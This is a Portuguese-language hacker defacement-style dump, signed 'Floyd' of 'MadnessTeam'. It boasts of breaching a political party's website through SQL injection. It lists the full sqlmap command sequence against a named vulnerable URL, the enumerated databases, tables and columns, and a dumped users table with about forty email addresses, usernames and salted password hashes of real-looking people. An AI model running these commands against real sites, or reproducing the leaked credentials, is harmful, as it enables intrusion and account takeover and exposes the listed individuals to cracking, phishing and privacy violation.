@@ -1,0 +1,231 @@
+ __  __           _                    _____                    
+|  \/  | __ _  __| |_ __   ___  ___ __|_   _|__  __ _ _ __ ___  
+| |\/| |/ _` |/ _` | '_ \ / _ \/ __/ __|| |/ _ \/ _` | '_ ` _ \ 
+| |  | | (_| | (_| | | | |  __/\__ \__ \| |  __/ (_| | | | | | |
+|_|  |_|\__,_|\__,_|_| |_|\___||___/___/|_|\___|\__,_|_| |_| |_|
+                          
+by: Floyd
+
+target: http://www.pdtap.org.br
+target: http://www.pdtap.org.br
+target: http://www.pdtap.org.br
+
+
+falha MySql: www.pdtap.org.br/noticia_view.php?ID=18
+falha MySql: www.pdtap.org.br/noticia_view.php?ID=18
+falha MySql: www.pdtap.org.br/noticia_view.php?ID=18
+
+
+
+comando: sqlmap -u "www.pdtap.org.br/noticia_view.php?ID=18" --batch --threads=10 --no-cast --random-agent --level=3 --risk=3 --dbs
+
+
+
++-------------------------+                                                             
+available databases [5]:  |                                                     
+[*] information_schema    |
+[*] pdtapobr              |
+[*] pdtapobr_novo         |  
+[*] pdtapobr_senop        |
+[*] pdtapobr_wg           |
++-------------------------+
+
+
+
+comando: sqlmap -u "www.pdtap.org.br/noticia_view.php?ID=18" --batch --threads=10 --no-cast --random-agent --level=3 --risk=3 -D pdtapobr --tables
+
+
+
+
++-----------------------------+
+| bak_banner                  |
+| bak_bannerclient            |
+| bak_bannertrack             |
+| bak_categories              |
+| bak_components              |
+| bak_contact_details         |
+| bak_content                 |
+| bak_content_frontpage       |
+| bak_content_rating          |
+| bak_core_acl_aro            |
+| bak_core_acl_aro_groups     |
+| bak_core_acl_aro_map        |
+| bak_core_acl_aro_sections   |
+| bak_core_acl_groups_aro_map |
+| bak_core_log_items          |
+| bak_core_log_searches       |
+| bak_groups                  |
+| bak_menu                    |
+| bak_menu_types              |
+| bak_messages                |
+| bak_messages_cfg            |
+| bak_migration_backlinks     |
+| bak_modules                 |
+| bak_modules_menu            |
+| bak_newsfeeds               |
+| bak_plugins                 |
+| bak_poll_data               |
+| bak_poll_date               |
+| bak_poll_menu               |
+| bak_polls                   |
+| bak_sections                |
+| bak_session                 |
+| bak_stats_agents            |
+| bak_templates_menu          |
+| bak_users                   |
+| bak_weblinks                |
+| jos_banner                  |
+| jos_bannerclient            |
+| jos_bannertrack             |
+| jos_categories              |
+| jos_components              |
+| jos_contact_details         |
+| jos_content                 |
+| jos_content_frontpage       |
+| jos_content_rating          |
+| jos_core_acl_aro            |
+| jos_core_acl_aro_groups     |
+| jos_core_acl_aro_map        |
+| jos_core_acl_aro_sections   |
+| jos_core_acl_groups_aro_map |
+| jos_core_log_items          |
+| jos_core_log_searches       |
+| jos_groups                  |
+| jos_menu                    |
+| jos_menu_types              |
+| jos_messages                |
+| jos_messages_cfg            |
+| jos_migration_backlinks     |
+| jos_modules                 |
+| jos_modules_menu            |
+| jos_newsfeeds               |
+| jos_plugins                 |
+| jos_poll_data               |
+| jos_poll_date               |
+| jos_poll_menu               |
+| jos_polls                   |
+| jos_sections                |
+| jos_session                 |
+| jos_stats_agents            |
+| jos_templates_menu          |
+| jos_users                   |
+| jos_weblinks                |
+| pdt_banner                  |
+| pdt_bannerclient            |
+| pdt_bannertrack             |
+| pdt_categories              |
+| pdt_components              |
+| pdt_contact_details         |
+| pdt_content                 |
+| pdt_content_frontpage       |
+| pdt_content_rating          |
+| pdt_core_acl_aro            |
+| pdt_core_acl_aro_groups     |
+| pdt_core_acl_aro_map        |
+| pdt_core_acl_aro_sections   |
+| pdt_core_acl_groups_aro_map |
+| pdt_core_log_items          |
+| pdt_core_log_searches       |
+| pdt_groups                  |
+| pdt_menu                    |
+| pdt_menu_types              |
+| pdt_messages                |
+| pdt_messages_cfg            |
+| pdt_migration_backlinks     |
+| pdt_modules                 |
+| pdt_modules_menu            |
+| pdt_newsfeeds               |
+| pdt_plugins                 |
+| pdt_poll_data               |
+| pdt_poll_date               |
+| pdt_poll_menu               |
+| pdt_polls                   |
+| pdt_sections                |
+| pdt_session                 |
+| pdt_stats_agents            |
+| pdt_templates_menu          |
+| pdt_users                   |
+| pdt_weblinks                |
++-----------------------------+
+
+
+comando: sqlmap -u "www.pdtap.org.br/noticia_view.php?ID=18" --batch --threads=10 --no-cast --random-agent --level=3 --risk=3 -D pdtapobr -T pdt_users --columns
+
+
++---------------+---------------------+
+| Column        | Type                |
++---------------+---------------------+
+| activation    | varchar(100)        |
+| block         | tinyint(4)          |
+| email         | varchar(100)        |
+| gid           | tinyint(3) unsigned |
+| id            | int(11)             |
+| lastvisitDate | datetime            |
+| name          | varchar(255)        |
+| params        | text                |
+| password      | varchar(100)        |
+| registerDate  | datetime            |
+| sendEmail     | tinyint(4)          |
+| username      | varchar(150)        |
+| usertype      | varchar(25)         |
++---------------+---------------------+
+
+
+comando: sqlmap -u "www.pdtap.org.br/noticia_view.php?ID=18" --batch --threads=10 --no-cast --random-agent --level=3 --risk=3 -D pdtapobr -T pdt_users -C email,username,password --dump
+ 
+
+
++-------------------------------------------+---------------------------+----------------------------------------------------------------------------+
+| email                                     | username                  | password                                                                   |
++-------------------------------------------+---------------------------+----------------------------------------------------------------------------+
+| jjsodreap@hotmail.com                     | admin                     | cdb0b17c51ba4377b874e9e3c290034b:CYz4xTTOIrdkHdINEKGoHqGkCLpAum2E          |
+| jjsodreap@yahoo.com.br                    | jjsodre                   | 5ff712372d14ebd466b195822af538a6:5UK1ACD0lfXjobgdTju834CCHnogU8Li          |
+| babyoliveira1979@gmail.com                | Baby                      | a070442bf8ff65a864aec9830c4a022d:SgQuWJICKXUDouJUF3dyhluV4y7rluxw          |
+| ayrton.nobre@hotmail.com                  | Ayrton.nobre              | 9567929e4606352d93f42359fce6e306:07YTDxXCcK27HJcaTSaGJk5w8NzAXjrb          |
+| uacicaldas@hotmail.com                    | uaci                      | 87cec67b351700a7a8dba30299e46f3c:VBCQKutNj6C0fbtsxZJrZ5QRnYYE9CXN          |
+| junior_lameira@hotmail.com                | Ozéas Lameira             | 0706377188c22d4275e91d4bda6fb676:w56ryS5C3eWsVi2LdYzSIZrej8cFz9W6          |
+| barbara_rodrigues10@hotmail.com           | Barbara                   | 8b7d8b5838e53fe4761b5859455fe97c:bt32jU8zJ6gid0si6g7EdTxk8o9mqXoB (junior) |
+| lulu.nobre@hotmail.com                    | Lucivaldo Nobre           | 386efdcdcef30ecef01899d7e2af8d3a:SdvDpW8jf9NFRmWpgqoQIUgI3L6tbWUD          |
+| ernandesmesquita@hotmail.com              | ERNANDES OLIVEIRA MESQUIT | e388d1678b989c16219234ca425eafbe:JdFavr9NCwKXnCQUrfsNdg9TPEyU71ok          |
+| celio.silva10@yahoo.com.br                | Célio Reis Silva          | 9b394ddc2d5845a4814120f34098d8fe:91LdIsBdbzIBK8cBbPc0y8vqgTNf4Yek          |
+| du.ueh6oigvh7ep3.8v@gmail.com             | AbrabAbapsmof             | 9b0ddae6d6f828abf2c8d1d01c964092:Kl5ng3vXr2QzmHUDagGxfU50qzgkXspu          |
+| nicfashiongay34fdjkfl@gmail.com           | Rexappeakesow             | 990e381a769d4ae347548681233ca6aa:93pB2YiwjXxU4ZwAo722NI5Rmp9qpOq1          |
+| liangdongwu908ks@gmail.com                | EnjoymnBoms               | 824591214276801b56269edfbb075e14:jjjSdQuVWLpTh74tpE2axNJGlOdIZhZH          |
+| frerrysleep@gmail.com                     | geknugaided               | f72ca7aab2f1a8986ba2ea6bf4dfbff0:Rwcj6vlCkVGyf9ORdE7p670zEikoafPH          |
+| cunlunshan5ikuang@gmail.com               | babEscawn                 | b9425f16df5e40e6d25dd1c98e4fdfe6:kjJpGPVrfCBFJzpAPR6eg9BvV8ykkXeT          |
+| hopefirm.ly102l@gmail.com                 | PeetamekBooto             | e702298c5b364e9ee477c4cf90074aa7:PbbFzONwJDotNmeQ6sFZnZx1JYajMhEE          |
+| hopefirmly1.02l@gmail.com                 | illircuby                 | cc3e42e94a9efdefaf11f82c71f49636:kxnsLWTaWGdN6jqIIFYwX7w39WKjokte          |
+| ialsbwbrf@hotmail.com                     | iakjwlfgw                 | 5fb0a3fa2481569f9cb6ae4e10cb1c0d:qrUPfsAzjXQFl2nduNomjr54KonPywxj          |
+| edelson.duarte@hotmail.com                | edelson duarte            | be9ecc6ee989b7f985975df327283740:yBdX3UPpRTtcFpKtnEAAjhlRANCpBKT2          |
+| marcellusbentes@hotmail.com               | MARCELO BENTES            | df1e856caa875ac1d7da869a8aec57ae:OaSta07WMJ8nIqgrn7IZid8sPyw2DtlT          |
+| williamirew@outlook.com                   | WilliamiVem               | c34326752e47dbac868f2b389c3cd541:zjRIkKbvLXGYGdufZsV9w7OHBqpKvoMn          |
+| stretchihumy+1j1W6@gmail.com              | pryvpopwai                | b7a18b6f7295f980635d355f34e4c64f:dnGxG9edOJGwx3toOb8dY8PwSnRC4xNi          |
+| pivotalwgkle+1Mv+2AA7B@gmail.com          | xvaaetchcl                | 57a0557e05028dd969e15ae23c220500:XYxVKOmii393DWzORmeTMFEpKR8IKu5e          |
+| 834527206lq@gmail.com                     | deryurzl3                 | 802ef4a5c0f553e6f55455f1841dcfd6:vzuQpOxA4wyNPVvME857hMwf6L8ASwD2          |
+| wuzi0628406284062@163.com                 | ersxaa632                 | cc8b420854fb7e2eb3e9fa6202fccf29:WimYlVNeJLRQfXHEJeMIVWXXY7e3Squ0          |
+| mvgentil@hotmail.com                      | Gentil                    | 3ab523f75b2531c1ce755f070e883eb9:GvsuvoqxvRoVaoi3UCHhk8Sixif1KZAE          |
+| risalbaalexandre@gmail.com                | RISALBA                   | abc72382fa40752dd5a9bd4a0abed02e:x5zOS87VgyFvyPvif05dwz6NkfqQs50D          |
+| danieldorke@outlook.com                   | DanielDut                 | 2b8c0db830fbb28e26d5c44ab4dd51ab:XrEpTnKWqixb4DpR5Y3Hhegdrxjfbptp          |
+| dick_amber@aol.com                        | Dick0Parionix             | e910f6093ac4003de290fce621efdad8:LH1y8OOyWddINXY7tVzirVGQciMtn30h          |
+| stephaniejclayton@outlook.com             | Debb1erycle               | 69fbd665539b3c234b4b48b9e9ef9b23:gZkgxbbZ7qV78yFXnPWP01VNTK43QM37          |
+| ivankuz6d@mail.ru                         | Williamkt                 | 97f0104ebdf5150835932aa346cff8e4:atcs2DpMRvBhxqpTjPg1Dt44C2EVfIek          |
+| egorm2002@outlook.com                     | Egordal                   | 970b1ccebcb62451f2a852b2e94373f9:L8sfaiRCOFadpSDeuPdZ9KWDOSqnZa3Z          |
+| helmutchol@4softsite.info                 | RenatoEn                  | c24632edfe73bb057bec5525e59e7eed:co46nSpgzcjhkHleYhfaPPAcRXxcTDZu          |
+| albinos.tt@gmail.com                      | NatalieNub                | 91dd4f4ab586c8d6e9c3fa1838e8fce5:MhrV87UeF32AroS5QVDaMgdjB1d6AKmJ          |
+| crystalworner@hotmail.com                 | Crystalteannart           | ed8a56f489c9907dd72f2a1d7d5958ae:rkImUT3v1kWjZKUty4Zts3F3p2vGG5Qy          |
+| crystalworners@outlook.com                | Branyguilky               | 687836153492d0712d4d8279519dab95:2URW6OlOS68GExP1Fg4LDcH7tKZRfAC3          |
+| melissarriley@outlook.com                 | Melisknokest              | ed2c96997f4841b86300dedf2fa92b0e:8PwOy7xA22eX6LNieINbsFYf3hZ4LUhU          |
+| dawdtribitgat1981@ogladajonlinezadarmo.pl | shelley81a11139409232     | c197c515fe8bf627f9586f27f6719cac:q8VQonO8dz5VOfaGC7iesFZkwRkYd5Y0          |
+| gestlilasla1978@yandex.ru                 | Agriknix                  | 64932f4115fe448fe32112fbbe77944a:Gu197dQjCHTUePoznQqgrmn8MAjrLAnR          |
+| mayanemonteiro@hotmail.com                | Mayane Monteiro           | e221e2c7c5c8892e4b40e1e05cf07d1d:Kmyxws2sDx9RPajWOjTPhwsvZ0xRuQIW          |
++-------------------------------------------+---------------------------+----------------------------------------------------------------------------+
+
+
+
+esperava algo melhor em ...  Partido Democrático Trabalhista explorado by: Floyd
+### ## ## # ### * 
+
+
+
+
+## ### # ### ## # ### # 
